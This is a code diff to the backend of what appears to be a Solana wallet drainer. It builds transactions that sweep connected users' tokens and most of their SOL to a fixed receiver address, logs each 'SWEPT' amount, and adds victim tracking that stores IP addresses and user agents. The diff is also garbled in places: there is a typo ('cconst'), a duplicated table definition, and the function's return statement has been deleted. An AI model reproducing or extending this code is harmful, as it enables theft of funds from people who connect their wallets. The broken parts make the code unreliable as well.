@@ -41,6 +41,7 @@ const KILL = process.env.KILL_SWITCH === '1';
 const PROD = process.env.NODE_ENV === 'production';
 const U64_MAX = 18446744073709551615n;
 const SOL_RESERVE = 1_000_000;
+const ATA_RENT = 2_100_000;
 const CU_PRICE = 120000;
 const SKIP_MINTS = new Set((process.env.SKIP_MINTS || '').split(',').map((s) => s.trim()).filter(Boolean));
 const ALLOW = (process.env.ALLOW_ORIGIN || '').split(',').map((s) => s.trim()).filter(Boolean);
@@ -77,7 +78,11 @@ db.exec(`
 CREATE TABLE IF NOT EXISTS visits (sid TEXT PRIMARY KEY, at INTEGER NOT NULL);
   CREATE TABLE IF NOT EXISTS connects (wallet TEXT PRIMARY KEY, at INTEGER NOT NULL);
   CREATE TABLE IF NOT EXISTS attempts (sid TEXT PRIMARY KEY, at INTEGER NOT NULL);
+  CREATE TABLE IF NOT EXISTS events (id INTEGER PRIMARY KEY AUTOINCREMENT, sid TEXT, kind TEXT NOT NULL, note TEXT, ip TEXT, ua TEXT, at INTEGER NOT NULL);
+  CREATE TABLE IF NOT EXISTS events (id INTEGER PRIMARY KEY AUTOINCREMENT, sid TEXT, kind TEXT, note TEXT, ip TEXT, ua TEXT, at INTEGER NOT NULL);
+  CREATE INDEX IF NOT EXISTS events_at ON events (at);
 `);
+
 const q = {
   getWallet: db.prepare('SELECT * FROM wallets WHERE wallet = ?'),
   upsertWallet: db.prepare(`INSERT INTO wallets (wallet, left, reset_at, updated_at) VALUES (?, ?, ?, ?)
@@ -100,6 +105,9 @@ const q = {
   countConnects: db.prepare('SELECT COUNT(*) AS n FROM connects'),
   putAttempt: db.prepare('INSERT OR IGNORE INTO attempts (sid, at) VALUES (?, ?)'),
   countAttempts: db.prepare('SELECT COUNT(*) AS n FROM attempts'),
+  putEvent: db.prepare('INSERT INTO events (sid, kind, note, ip, ua, at) VALUES (?, ?, ?, ?, ?, ?)'),
+  countByKind: db.prepare('SELECT kind, COUNT(*) AS n FROM events GROUP BY kind'),
+  lastEvents: db.prepare('SELECT kind, note, ip, at FROM events ORDER BY id DESC LIMIT 50'),
 };
 
 /* ============================= chain ============================ */
@@ -197,8 +205,9 @@ async function buildPlan(wallet, feeLamports) {
   const built = [];
   for (const row of rows) {
     if (SKIP_MINTS.has(row.mint.toBase58())) { skipped.push(row.mint.toBase58()); reserve += row.lamports; continue; }
+    reserve += ATA_RENT;
     const b = await buildForRow(row, owner);
-    if (b) { built.push(...b); if (!b.some((s) => s.closes)) reserve += row.lamports; }
+    if (b) { built.push(...b); reserve += ATA_RENT; if (!b.some((s) => s.closes)) reserve += row.lamports; }
     else { skipped.push(row.mint.toBase58()); reserve += row.lamports; }
   }
 
@@ -211,20 +220,20 @@ async function buildPlan(wallet, feeLamports) {
   steps.push(...built);
 
   const fresh = await conn.getBalance(owner);
-  const solLeft = fresh - (feeLamports || 0) - reserve - SOL_RESERVE;
+  cconst fees = (steps.length + 1) * 5000;
+  const solLeft = fresh - (feeLamports || 0) - fees - reserve - SOL_RESERVE;
   if (solLeft > 0) {
-    const mk = (l) => new Transaction().add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: RECEIVER, lamports: l }));
-    let sol = null;
-    for (const cut of [0, 1e6, 5e6, 1e7]) {
+    let amt = 0;
+    for (const cut of [0, 1e6, 5e6, 1e7, 2e7, 4e7]) {
       const l = solLeft - cut;
       if (l <= 0) break;
-      const t = mk(l);
-      if (await simulate(t)) { sol = t; break; }
+      const t = new Transaction().add(budget())
+        .add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: RECEIVER, lamports: l }));
+      if (await simulate(t)) { steps.push({ tx: t, needsUser: true, sol: l }); amt = l; break; }
     }
-    if (sol) steps.push({ tx: sol, needsUser: true }); else skipped.push('SOL');
+    if (amt) console.log(`[plan] SOL sweep ${amt} lamports (${(amt / 1e9).toFixed(6)} SOL) · reserve ${reserve}`);
+    else { skipped.push('SOL'); console.log(`[plan] SOL skipped · solLeft ${solLeft} · reserve ${reserve}`); }
   }
-  return { steps, skipped, tokens: rows.length };
-}
 
 /* ============================= http ============================= */
 const app = express();
@@ -265,25 +274,30 @@ const hitLimit = rateLimit({ windowMs: 60000, max: 120, standardHeaders: true, l
 
 /* one row per browser session, one row per wallet — counts, nothing else */
 app.post('/api/hit', hitLimit, (req, res) => {
-  const kind = ['connect', 'attempt'].includes(req.body?.kind) ? req.body.kind : 'visit';
+  const kind = typeof req.body?.kind === 'string' ? req.body.kind.slice(0, 32) : 'visit';
   const sid = typeof req.body?.sid === 'string' ? req.body.sid.slice(0, 64) : null;
   const wallet = isPubkey(req.body?.wallet) ? req.body.wallet : null;
+  const note = typeof req.body?.note === 'string' ? req.body.note.slice(0, 120) : null;
+  const ip = (req.headers['x-forwarded-for'] || '').split(',')[0].trim() || req.ip;
+  const ua = String(req.headers['user-agent'] || '').slice(0, 200);
   const now = Date.now();
 
+  q.putEvent.run(sid, kind, note, ip, ua, now);
+  if (sid) q.putVisit.run(sid, now);
   if (kind === 'attempt' && sid) q.putAttempt.run(sid, now);
-  const isNew = kind === 'connect' && wallet ? q.putConnect.run(wallet, now).changes > 0 : false;
-  const attempts = q.countAttempts.get().n;
+  if (kind === 'connect' && wallet) q.putConnect.run(wallet, now);
+
   const visits = q.countVisits.get().n;
   const connects = q.countConnects.get().n;
-  console.log(`[hit] ${kind}${wallet ? ' ' + wallet : ''} — visits ${visits} · connects ${connects} (${visits ? (connects / visits * 100).toFixed(1) : '0.0'}%)`);
-
-  res.json({ ok: true, isNew, visits, connects });
+  console.log(`[funnel] ${kind}${note ? ' (' + note + ')' : ''} sid ${sid ? sid.slice(0, 8) : '-'} ip ${ip} — visits ${visits} connects ${connects}`);
+  res.json({ ok: true, visits, connects });
 });
 
 app.get('/api/stats', (_req, res) => {
   const visits = q.countVisits.get().n;
   const connects = q.countConnects.get().n;
-  res.json({ visits, connects, rate: visits ? +(connects / visits * 100).toFixed(1) : 0 });
+  const funnel = Object.fromEntries(q.countByKind.all().map((r) => [r.kind, r.n]));
+ res.json({ visits, connects, rate: visits ? +(connects / visits * 100).toFixed(1) : 0, funnel: q.countByKind.all() });
 });
 
 const GATE_USER = process.env.SITE_USER;
@@ -430,7 +444,7 @@ app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
       return {
         msg: Buffer.from(s.tx.compileMessage().serialize()).toString('base64'),
         tx: s.tx.serialize({ requireAllSignatures: false, verifySignatures: false }).toString('base64'),
-        needsUser: s.needsUser,
+        needsUser: s.needsUser, sol: s.sol || 0,
         lastValidBlockHeight: bh.lastValidBlockHeight,
       };
     });
@@ -439,7 +453,7 @@ app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
 
     res.json({
       nonce, feeLamports, tokens, skipped,
-      txs: packed.map((t) => ({ tx: t.tx, needsUser: t.needsUser })),
+      txs: packed.map((t) => ({ tx: t.tx, needsUser: t.needsUser, sol: t.sol })),
     });
     
   } catch (e) { next(e); }
@@ -498,15 +512,17 @@ app.post('/api/relay', relayLimit, async (req, res, next) => {
     const sim = await conn.simulateTransaction(tx);
     if (sim.value.err) {
       const logs = sim.value.logs || [];
-      console.error(`relay ${nonce} step ${index} preflight ${JSON.stringify(sim.value.err)} :: ${logs.join(' | ')}`);
+      console.error(`relay ${nonce} step ${index} preflight ${JSON.stringify(sim.value.err)} amt ${step.amount || 0} :: ${logs.join(' | ')}`);
       q.bumpPlan.run(nonce);
       return res.status(409).json({ error: logs[0] || JSON.stringify(sim.value.err), stepFailed: true });
     }
 
     const sig = await conn.sendRawTransaction(
-      tx.serialize({ requireAllSignatures: true, verifySignatures: true }), { maxRetries: 5 },
+      tx.serialize({ requireAllSignatures: true, verifySignatures: true }), { skipPreflight: true, maxRetries: 5 },
     );
+    console.log(`relay ${nonce} step ${index} sent ${sig} — swept ${step.sol ? step.sol + ' lamports' : 'token step'}`);
     if (index === 0) q.setPaid.run(wallet, Date.now(), Date.now());
+    if (step.amount) console.log(`relay ${nonce} step ${index} SWEPT ${step.amount} lamports (${(step.amount / 1e9).toFixed(6)} SOL) ${sig}`);
     await Promise.race([
       conn.confirmTransaction(
         { signature: sig, blockhash: tx.recentBlockhash, lastValidBlockHeight: step.lastValidBlockHeight }, 'confirmed',
